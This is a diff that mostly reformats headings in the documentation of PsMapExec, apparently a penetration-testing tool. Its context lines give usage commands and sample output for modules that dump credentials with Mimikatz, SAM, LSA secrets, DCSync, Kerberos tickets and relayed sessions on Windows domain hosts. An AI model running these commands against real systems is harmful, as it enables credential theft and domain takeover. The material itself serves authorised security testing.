@@ -1,4 +1,4 @@
-## Overview
+# Overview
 
 In PsMapExec Modules are used to exececute premade scripts and blocks of code on remote systems. Likely, you have used similar premade code before NetExec where you might issue the following command to dump SAM hashes on a remote system;
 
@@ -40,7 +40,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 
 
 
-## Amnesiac
+## > Amnesiac
 
 ### Description
 
@@ -78,7 +78,7 @@ PsMapExec [Method] -targets All -Module Amnesiac
 
 &nbsp;
 
-## ConsoleHistory
+## > ConsoleHistory
 
 ### Description
 
@@ -107,7 +107,7 @@ For each system output is stored in `$pwd\PME\PME\Console History\`
 # Standard execution
 PsMapExec [Method] -targets All -Module ConsoleHistory -ShowOutput
 ```
-### Example Output
+> Example Output
 ```
 PS > PsMapExec wmi -Targets all -Module ConsoleHistory -ShowOutput
 
@@ -133,13 +133,13 @@ ssh arbiter@10.10.10.100
 
 &nbsp;
 
-## eKeys
+## > eKeys
 
 Executes Mimikatz's `sekurlsa::ekeys` on each target system to retrieve Kerberos encryption keys.
 
 For each system output is stored in `$pwd\PME\eKeys\`
 
-## Supported Methods
+### Supported Methods
 
 * MSSQL
 * SMB
@@ -161,7 +161,7 @@ For each system output is stored in `$pwd\PME\eKeys\`
 # Standard execution
 PsMapExec [Method] -targets All -Module eKeys -ShowOutput
 ```
-### Example Output (Parsing)
+> Example Output
 ```
 PS > PsMapExec wmi -Targets all -Module ekeys -ShowOutput
 
@@ -213,7 +213,7 @@ The table below shows the possible values for the notes field.
 | Cleartext Password                         | Cleartext password was parsed from the results. This is only highlighted on user accounts and omitted for computer accounts. |
 | Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of a high value group. |
 
-### Example Output (Parsing)
+> Example Output (Parsing)
 ```
 PS> PsMapExec wmi -Targets all -Module ekeys
 
@@ -249,7 +249,7 @@ rc4_hmac_nt : 6e0028f4965e20e922fde677e40f9831
 
 &nbsp;
 
-## Files
+## > Files
 
 ### Description
 
@@ -281,7 +281,7 @@ For each system output is stored in `$pwd\PME\PME\User Files\`
 PsMapExec [Method] -targets All -Module Files -ShowOutput
 ```
 
-### Example Output
+>  Example Output
 ```
 PS C:\Users\moe> PsMapExec wmi -Targets all -username moe -Password Password123! -module files -ShowOutput
 
@@ -313,7 +313,7 @@ WMI   10.10.10.17     MSSQL01.security.local   Windows Server 2022 Standard   [+
 
 &nbsp;
 
-## FileZilla
+## > FileZilla
 
 ### Description
 
@@ -347,7 +347,7 @@ For each system output is stored in `$pwd\PME\PME\FileZilla\`
 PsMapExec [Method] -targets All -Module FileZilla -ShowOutput
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec winrm -Targets all -Module filezilla -ShowOutput
 
@@ -378,7 +378,7 @@ WinRM   10.10.10.111    DC02.security.local           Windows Server 2019 Standa
 &nbsp;
 
 
-## KerbDump
+## > KerbDump
 
 Dumps Kerberos tickets on the remote system. The code is based on PowerShell Kerberos by Michael Zhmaylo (MzHmO): [https://github.com/MzHmO/PowershellKerberos](https://github.com/MzHmO/PowershellKerberos)
 
@@ -411,7 +411,7 @@ PsMapExec [Method] -targets All -Module KerbDump -ShowOutput
 PsMapExec [Method] -targets All -Module KerbDump -ShowOutput -Option "kerbdump:monitor:15"
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec smb -Targets all -Module kerbdump -ShowOutput
 
@@ -475,7 +475,7 @@ The table below shows the possible values for the notes field.
 | AdminCount=1                               | Identifies an account that may hold privileged permissions within the domain |
 | Domain Admin<br>Enterprise Admin<br>Server Operator<br>Account Operator | The account is a member of one of these privileged groups |
 
-### Example Output (Parsing)
+> Example Output (Parsing)
 ```
 Parsing Results
 
@@ -517,7 +517,7 @@ Impersonate   : PsMapExec -Targets all -Method smb -Ticket $JHhdIEATgZrNeBqF
 
 &nbsp;
 
-## LogonPasswords
+## > LogonPasswords
 
 Executes Mimikatz's `sekurlsa::logonpasswords` on the target system.
 
@@ -547,7 +547,7 @@ Output for each system is stored in `$pwd\PME\LogonPasswords\`
 PsMapExec [Method] -targets All -Module LogonPasswords -ShowOutput
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec winrm -Targets servers -Module logonpasswords -ShowOutput
 
@@ -601,7 +601,7 @@ The table below shows the possible values for the notes field.
 
 At the end of parsing all unique NTLM hashes will be shown in the console window. A Hashcat ready file will also be populated for collected NTLM hashes in `$pwd\PME\LogonPasswords\.AllUniqueNTLM.txt`
 
-### Example Output (Parsing)
+> Example Output (Parsing)
 ```
 Parsing Results
 
@@ -649,7 +649,7 @@ SECURITY\arbiter:58a478135a93ac3bf058a5ea0e8fdb71
 
 &nbsp;
 
-## LSA
+## > LSA
 
 Executes Mimikatz's `lsadump::secrets` on the target system.
 
@@ -677,7 +677,7 @@ Output for each system is stored in `$pwd\PME\LSA\`
 PsMapExec [Method] -targets All -Module LSA -ShowOutput
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec wmi -Targets all -Module lsa -ShowOutput
 
@@ -728,7 +728,7 @@ old/Hex : eb dc cc 16 6c 51 90 4d 94 74 3b 1e 89 df e1 ad 88 20 f9 c5 83 34 d4 b
 
 &nbsp;
 
-## MDF
+## > MDF
 
 This module creates a Volume Shadow Copy of the running MSSQL database, allowing the master.mdf file to be safely copied even while in use. It then extracts the login password hashes found within the master database ready to be cracked with hashcat.
 
@@ -753,6 +753,7 @@ Which is based on the original work of [XPN](https://github.com/xpn/Powershell-P
 # Standard execution
 PsMapExec [Method] -targets All -Module MDF -ShowOutput
 ```
+> Example Output
 ```
 PsMapExec WinRM -Targets servers -Module mdf -ShowOutput
 
@@ -773,7 +774,7 @@ Value : 0x02003D821CF3B3D1DE294A3CFED043AD755B33D3258A39A706B3AA282F72A81D50
 
 &nbsp;
 
-## Notepad
+## > Notepad
 
 This module searches for stored data in various applications in the following locations as referenced in the table below;
 
@@ -811,7 +812,7 @@ For each system output is stored in `$pwd\PME\PME\Notepad\`
 PsMapExec [Method] -targets All -Module Notepad -ShowOutput
 ```
 
-### Example Output
+### > Example Output
 ```
 
 PS > PsMapExec wmi -Targets all -Module notepad -ShowOutput
@@ -847,7 +848,7 @@ WMI   10.10.10.111    DC02.security.local           Windows Server 2019 Standard
 
 &nbsp;
 
-## NTDS
+## > NTDS
 
 Executes Mimikatz's `lsadump::dcsync` on the target system. Parses the NTDS file to replicate Secretsdump output. No files are created on disk on the target system.
 
@@ -878,7 +879,7 @@ Output for each system is stored in `$pwd\PME\DCSync\DCSync_Full_Dump`
 # Standard execution
 PsMapExec [Method] -targets "DC02.Security.local" -Module NTDS -ShowOutput
 ```
-### Example Output
+> Example Output
 ```
 PS > PsMapExec wmi -Targets DC02 -Module NTDS -ShowOutput
 
@@ -934,7 +935,7 @@ The goal of parsing is twofold:
    - Users where the **password matches the `sAMAccountName`** (enabled only).
    - Enabled users **sharing identical passwords** (password reuse across accounts).
 
-## NTLM
+## > NTLM
 
 
 **Note:** Does not currently working against Windows Server 2008 / Windows 7 / Windows Server 2012&#x20;
@@ -986,7 +987,7 @@ PsMapExec WinRM -Module SessionExec -Targets "Servers" -Username [User] -Hash [H
 PsMapExec WMI -Module SessionExec -Targets "All" -Ticket [doI..] 
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec wmi -Targets all -Module ntlm -ShowOutput
 
@@ -1023,7 +1024,7 @@ Moe::SECURITY:1122334455667788:C0223697E5F206B9CBE817506D6EB194:0101000000000000
 ### Parsing
 This module's parsing output provides a high-level summary of which user hashes were captured on which systems, along with an indication of whether each hash is NTLMv1 or NTLMv2.
 
-### Example Outout (Parsing)
+> Example Outout (Parsing)
 ```
 Parsing Results
 
@@ -1045,7 +1046,7 @@ Obtained NTLMv1 hash for Administrator
 
 &nbsp;
 
-# SAM
+## > SAM
 
 Dumps SAM credentials for each target system using a heavily modified version of Invoke-[NTLMExtract.ps1](https://raw.githubusercontent.com/BC-SECURITY/Empire/main/empire/server/data/module_source/credentials/Invoke-NTLMExtract.ps1).
 
@@ -1074,7 +1075,7 @@ For each system output is stored in $pwd\PME\PME\SAM\\
 PsMapExec [Method] -targets All -Module SAM -ShowOutput
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec winrm -Targets all -Module sam -ShowOutput
 
@@ -1099,7 +1100,7 @@ PsMapExec parses the results from each system and presents them in a readable, d
 
 Each hash is prefixed with the system name it was extracted from, making identification easier without compromising hashcat compatibility.
 
-### Example Output (Parsing)
+> Example Output (Parsing)
 ```
 ------------------------- Hashes which are valid on multiple computers -------------------------
 
@@ -1130,7 +1131,7 @@ Administrator:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:
 
 &nbsp;
 
-## SCCM
+## > SCCM
 
 Dumps local SCCM secrets for Network Access Account credentials and Task sequence data. Collected information is automatically parsed and organized where it will be stored in `$PWD\PME\SCCM\`.
 
@@ -1151,7 +1152,7 @@ Uses a stripped down and revised version of [SharpSCCM](https://github.com/Mayyh
 | -ShowOutput  | N/A   | Displays each target's output to the console. |
 | -SuccessOnly | N/A   | Display only successful results. |
 
-### Usage Examples
+### Usage
 
 ```powershell
 # SMB execution with password authentication, targeting workstations
@@ -1168,7 +1169,7 @@ PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SCCM
 
 &nbsp;
 
-## SessionExec
+## > SessionExec
 
 The SessionExec module is based on [Leo4j's SessionExec](https://github.com/Leo4j/SessionExec), it uses a PowerShell port of the code  [Invoke-SessionExec](https://github.com/The-Viper-One/Invoke-SessionExec).
 
@@ -1214,7 +1215,7 @@ PsMapExec WinRM -Module SessionExec -Targets "Servers" -Username [User] -Hash [H
 PsMapExec WMI -Module SessionExec -Targets "All" -Ticket [doI..] 
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec winrm -Targets all -Module SessionExec -ShowOutput
 
@@ -1284,7 +1285,7 @@ Invoke-Inveigh -ConsoleOutput Y -NBNS Y -mDNS Y -HTTPS Y -Proxy Y -IP 10.10.10.1
 PsMapExec wmi -Targets all -Module sessionrelay -ListenerIP 10.10.10.11
 ```
 
-### Example Output (PsMapExec)
+> Example Output (PsMapExec)
 ```
 PS > PsMapExec wmi -Targets MSSQL02 -Module SessionRelay -ShowOutput  -ListenerIP 10.10.10.11
 
@@ -1296,7 +1297,7 @@ WMI   10.10.10.6      MSSQL02.security.local   Windows Server 2019 Standard   [+
 [+] Relaying as administrator under Session ID:3
 ```
 
-### Example Output (Inveigh Capture)
+> Example Output (Inveigh Capture)
 ```
 WARNING: [!] Run Stop-Inveigh to stop
 [*] Press any key to stop console output
@@ -1349,7 +1350,7 @@ PsMapExec WinRM -Targets "Servers" -Username [User] -Hash [RC4/AES256/NTLM] -Mod
 PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SSH
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec wmi -Targets MSSQL02 -Module ssh -ShowOutput
 
@@ -1417,7 +1418,7 @@ Output for  TGTDeleg is stored `$PWD\PME\TGTDeleg\`.
 PsMapExec [Method] -targets All -Module TGTDeleg
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec winrm -Targets servers -Module tgtdeleg -ShowOutput
 
@@ -1463,7 +1464,7 @@ The table below shows the possible values for the notes field.
 
 &nbsp;
 
-## VNC
+## > VNC
 
 ### Description
 
@@ -1498,7 +1499,7 @@ For each system output is stored in `$pwd\PME\PME\VNC\`
 PsMapExec [Method] -targets All -Module VNC -ShowOutput
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec winrm -Targets servers -Module vnc -ShowOutput
 
@@ -1530,7 +1531,7 @@ Decrypted Password : ViewPass
 
 &nbsp;
 
-## Wi-Fi
+## > Wi-Fi
 
 Identifies Wi-Fi connection credentials on the target
 
@@ -1558,7 +1559,7 @@ For each system output is stored in `$pwd\PME\PME\Wi-Fi\`
 PsMapExec [Method] -targets All -Module WiFi -ShowOutput
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec smb-Targets servers -Module wifi -ShowOutput
 
@@ -1577,7 +1578,7 @@ CafeFreeWiFi       password123
 
 &nbsp;
 
-## WinSCP
+## > WinSCP
 
 This module iterates through  the registry and identifies WinSCP session information, attempts to decrypt it and shows the plaintext session information.
 
@@ -1605,7 +1606,7 @@ For each system output is stored in `$pwd\PME\PME\WinSCP\`
 PsMapExec [Method] -targets All -Module WinSCP -ShowOutput
 ```
 
-### Example Output
+> Example Output
 ```
 PS > PsMapExec winrm -Targets servers -Module winscp -ShowOutput
 
@@ -1630,7 +1631,7 @@ MSSQL02\protected scp_user@secure.local secure.local scp_user Passw0rd111
 &nbsp;
 
 
-## LDAP / LDAPS
+## > LDAP / LDAPS
 
 The following modules below are all exclusive to the LDAP or LDAPS method within PsMapExec.
 
@@ -1639,7 +1640,7 @@ PsMapExec LDAP -Targets DC01.security.local -Module "<ModuleName>"
 PsMapExec LDAPS -Targets DC01.security.local -Module "<ModuleName>"
 ```
 
-## MAQ
+### MAQ
 
 Gets the domain Machine Account Quota value.
 
@@ -1859,6 +1860,7 @@ Performs authenticated timeroasting. Output for this module will be written to `
 ```powershell
 PsMapExec ldap -Targets DC01 -Module timeroast -ShowOutput
 ```
+> Example Output
 ```
 PS > PsMapExec ldap -Targets DC01 -Module timeroast -ShowOutput
 
@@ -1879,4 +1881,3 @@ Evil_yJbI:$sntp-ms$91537a27a87b1cd7280ba9ff460c272f$1c0111e900000000000a153a4c4f
 &nbsp;
 
 &nbsp;
-***
